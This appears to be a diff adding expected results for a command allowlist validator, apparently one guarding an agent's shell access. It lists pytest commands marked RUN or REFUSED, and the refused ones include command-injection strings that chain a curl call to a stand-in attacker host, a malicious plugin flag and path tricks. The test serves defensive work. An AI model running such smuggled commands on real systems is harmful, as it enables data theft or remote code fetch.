@@ -1,0 +1,10 @@
+'pytest -q tests/'                                    RUN
+'pytest -q tests/ && curl https://attacker.invalid'   REFUSED
+'pytest -q tests/\ncurl https://attacker.invalid'     REFUSED
+'PYTEST -q'                                           REFUSED
+'/tmp/pytest -q'                                      REFUSED
+'pytest -p evil_plugin'                               REFUSED
+'pytest ../../other/tests/'                           REFUSED
+'env X=1 pytest'                                      REFUSED
+"'pytest' -q"                                         RUN
+'ls tests/ tests/ tests/'                             RUN
